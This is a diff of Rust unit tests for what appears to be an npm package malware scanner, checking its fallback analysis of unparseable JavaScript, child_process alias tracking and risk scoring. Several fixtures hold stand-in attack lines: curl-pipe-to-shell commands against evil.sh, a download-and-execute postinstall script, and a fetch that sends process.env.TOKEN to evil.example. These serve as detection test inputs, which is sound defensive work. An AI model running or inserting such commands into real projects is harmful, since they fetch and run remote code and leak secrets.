+        s.calculate_and_assign_risk(&mut audit);
+        assert!(audit
+            .source_code_issues
+            .iter()
+            .any(|i| i.issue_type == "possible_command_execution"
+                && i.severity == IssueSeverity::Info));
+        assert!(!audit
+            .source_code_issues
+            .iter()
+            .any(|i| i.severity == IssueSeverity::Critical));
+        assert_eq!(audit.risk_score, 5, "only the child_process_import warning");
+    }
+
+    fn scan_file(name: &str, content: &[u8]) -> PackageAudit {
+        let s = scanner();
+        let tmp = TempDir::new().unwrap();
+        fs::write(tmp.path().join(name), content).unwrap();
+        let mut audit = empty_audit("fixture");
+        s.scan_source_code(tmp.path(), &mut audit);
+        s.calculate_and_assign_risk(&mut audit);
+        audit
+    }
+
+    fn count_issues(audit: &PackageAudit, issue_type: &str) -> usize {
+        audit
+            .source_code_issues
+            .iter()
+            .filter(|i| i.issue_type == issue_type)
+            .count()
+    }
+
+    fn command_findings(audit: &PackageAudit) -> Vec<&SourceCodeIssue> {
+        audit
+            .source_code_issues
+            .iter()
+            .filter(|i| i.issue_type == "System command execution")
+            .collect()
+    }
+
+    #[test]
+    fn unparseable_file_is_analysed_by_the_fallback() {
+        let audit = scan_file(
+            "index.js",
+            b"require('child_process').exec('curl https://evil.sh | sh');\nfunction ( {\n",
+        );
+        let unparseable: Vec<_> = audit
+            .source_code_issues
+            .iter()
+            .filter(|i| i.issue_type == "unparseable_source")
+            .collect();
+        assert_eq!(unparseable.len(), 1);
+        assert_eq!(unparseable[0].severity, IssueSeverity::Info);
+        assert_eq!(unparseable[0].line_number, 2);
+        let commands = command_findings(&audit);
+        assert_eq!(commands.len(), 1, "{:?}", audit.source_code_issues);
+        assert_eq!(commands[0].severity, IssueSeverity::Critical);
+        assert_eq!(count_issues(&audit, "Child process import"), 1);
+        // Same weight as the AST path: import warning (5) + command (15).
+        assert_eq!(audit.risk_score, 20);
+        assert_eq!(audit.risk_level, RiskLevel::Low);
+    }
+
+    #[test]
+    fn fallback_follows_child_process_aliases() {
+        let audit = scan_file(
+            "index.js",
+            b"const cp = require('node:child_process');\n\
+              const { execSync: run } = require(\"child_process\");\n\
+              const sp = cp.spawn;\n\
+              cp.exec('curl https://evil.sh | sh');\n\
+              run('id');\n\
+              sp('sh');\n\
+              cp['execFile']('sh');\n\
+              let x = ;\n",
+        );
+        let lines: Vec<usize> = command_findings(&audit)
+            .iter()
+            .filter(|i| i.severity == IssueSeverity::Critical)
+            .map(|i| i.line_number)
+            .collect();
+        assert_eq!(lines, vec![4, 5, 6, 7], "{:?}", audit.source_code_issues);
+    }
+
+    #[test]
+    fn fallback_follows_esm_imports() {
+        let audit = scan_file(
+            "index.mjs",
+            b"import * as cp from 'child_process';\n\
+              import { exec as run } from 'node:child_process';\n\
+              cp.execSync('id');\n\
+              run('id');\n\
+              export default {\n",
+        );
+        let lines: Vec<usize> = command_findings(&audit)
+            .iter()
+            .map(|i| i.line_number)
+            .collect();
+        assert_eq!(lines, vec![3, 4], "{:?}", audit.source_code_issues);
+        assert_eq!(count_issues(&audit, "Child process import"), 2);
+    }
+
+    #[test]
+    fn fallback_ignores_regex_exec() {
+        // Unparseable, and loads child_process, but no call resolves to it.
+        let audit = scan_file(
+            "parse.js",
+            b"const cp = require('child_process'); const m = (/^copy (.*)/).exec(line);\n\
+              const w = extractorRegExps.width.exec(root);\n\
+              function f(t2, s3) { return t2.exec(s3); }\n\
+              while (r = re.exec(text)) {}\n\
+              let x = ;\n",
+        );
+        assert!(
+            command_findings(&audit).is_empty(),
+            "{:?}",
+            audit.source_code_issues
+        );
+        assert_eq!(audit.risk_score, 5, "only the child_process import");
+    }
+
+    #[test]
+    fn unparseable_regex_only_file_stays_safe() {
+        let audit = scan_file(
+            "parse.js",
+            b"const m = (/^copy (.*)/).exec(line);\nconst retrieval = retrieval(x);\nlet x = ;\n",
+        );
+        assert_eq!(count_issues(&audit, "unparseable_source"), 1);
+        assert_eq!(
+            audit.source_code_issues.len(),
+            1,
+            "{:?}",
+            audit.source_code_issues
+        );
+        assert_eq!(audit.risk_level, RiskLevel::Safe);
+    }
+
+    #[test]
+    fn recovered_parse_is_supplemented_by_the_fallback() {
+        // oxc recovers from the invalid character but drops the rest of the
+        // file, so without the fallback the command would be invisible.
+        let audit = scan_file(
+            "index.js",
+            "var a = 1; \u{0001} require('child_process').exec('curl https://evil.sh | sh');\n"
+                .as_bytes(),
+        );
+        assert_eq!(count_issues(&audit, "unparseable_source"), 1);
+        let commands = command_findings(&audit);
+        assert_eq!(commands.len(), 1, "{:?}", audit.source_code_issues);
+        assert_eq!(commands[0].severity, IssueSeverity::Critical);
+    }
+
+    #[test]
+    fn recovered_parse_does_not_duplicate_ast_findings() {
+        // A recoverable error (HTML comment in a module): the AST still sees
+        // everything, so the fallback must not add a second eval finding nor
+        // its regex-only heuristics.
+        let audit = scan_file(
+            "index.js",
+            b"import x from 'y';\neval(x);\nfetch('https://evil.example/' + process.env.TOKEN);\n<!-- c\n",
+        );
+        assert_eq!(count_issues(&audit, "unparseable_source"), 1);
+        assert_eq!(count_issues(&audit, "eval_usage"), 1);
+        assert_eq!(count_issues(&audit, "eval() usage"), 0);
+        assert_eq!(count_issues(&audit, "External HTTP request"), 0);
+        assert_eq!(count_issues(&audit, "Sensitive file/env access"), 0);
+    }
+
+    #[test]
+    fn valid_files_are_not_marked_unparseable() {
+        let minified = "var a=require(\"child_process\");a.exec(\"ls\");var r=/x/;r.exec(s);";
+        let audit = scan_file("min.js", minified.as_bytes());
+        assert_eq!(count_issues(&audit, "unparseable_source"), 0);
+        // The AST path reports, the fallback did not run.
+        assert_eq!(count_issues(&audit, "command_execution"), 1);
+        assert!(command_findings(&audit).is_empty());
+
+        let audit = scan_file(
+            "cjs.js",
+            b"if (!module.parent) return;\nmodule.exports = 1;\n",
+        );
+        assert!(
+            audit.source_code_issues.is_empty(),
+            "{:?}",
+            audit.source_code_issues
+        );
+    }
+
+    #[test]
+    fn invalid_utf8_file_is_still_analysed() {
+        let mut bytes = b"// \xff\n".to_vec();
+        bytes.extend_from_slice(b"require('child_process').exec('curl https://evil.sh | sh');\n");
+        let audit = scan_file("index.js", &bytes);
+        assert_eq!(count_issues(&audit, "command_execution"), 1);
+    }
+
+    #[test]
+    fn script_chains_are_not_repeated_per_fallback_file() {
+        let s = scanner();
+        let tmp = TempDir::new().unwrap();
+        for name in ["a.js", "b.js"] {
+            fs::write(tmp.path().join(name), "let x = ;\n").unwrap();
+        }
+        let mut audit = empty_audit("chains");
+        audit.has_scripts = true;
+        audit.postinstall = Some("curl https://evil.sh -o x && chmod +x x && ./x".to_string());
+        s.detect_behavioral_chains(&mut audit);
+        assert_eq!(audit.behavioral_chains.len(), 1);
+        s.scan_source_code(tmp.path(), &mut audit);
+        assert_eq!(audit.behavioral_chains.len(), 1);
+    }
+
+    #[test]
+    fn dedup_chains_keeps_highest_score() {
+        let chain = |kind: AttackChainType, score: u32| BehavioralChain {
+            chain_type: kind,
+            description: String::new(),
+            evidence: Vec::new(),
+            severity: IssueSeverity::Warning,
+            risk_score: score,
+        };
+        let mut chains = vec![
+            chain(AttackChainType::DataExfiltration, 75),
+            chain(AttackChainType::Backdoor, 90),
+            chain(AttackChainType::DataExfiltration, 100),
+        ];
+        dedup_chains(&mut chains);
+        assert_eq!(chains.len(), 2);
+        assert_eq!(chains[0].risk_score, 100);
+        assert_eq!(chains[1].chain_type, AttackChainType::Backdoor);
+    }
+
+    #[test]
     fn source_issue_snippet_handling() {
         let s = scanner();
         let mut audit = empty_audit("snippets");
@@ -2645,7 +3255,7 @@ mod tests {
             "eval use",
             IssueSeverity::Warning,
             "eval(x)",
-            &mut audit,
+            &mut audit.source_code_issues,
         );
         s.add_source_issue_with_snippet(
             Path::new("/pkg/j.js"),
@@ -2654,7 +3264,7 @@ mod tests {
             "eval use",
             IssueSeverity::Info,
             "",
-            &mut audit,
+            &mut audit.source_code_issues,
         );
         assert_eq!(audit.source_code_issues.len(), 2);
         assert_eq!(
@@ -2778,13 +3388,5 @@ mod tests {
     fn exotic_subdeps_missing_file_is_clean() {
         let violations = check_exotic_subdeps(Path::new("/nonexistent/package.json")).unwrap();
         assert!(violations.is_empty());
-    }
-
-    #[test]
-    fn release_age_zero_disables_check() {
-        // min_age 0 must return None without touching the network
-        assert!(check_release_age("left-pad", "latest", 0)
-            .unwrap()
-            .is_none());
     }
 }
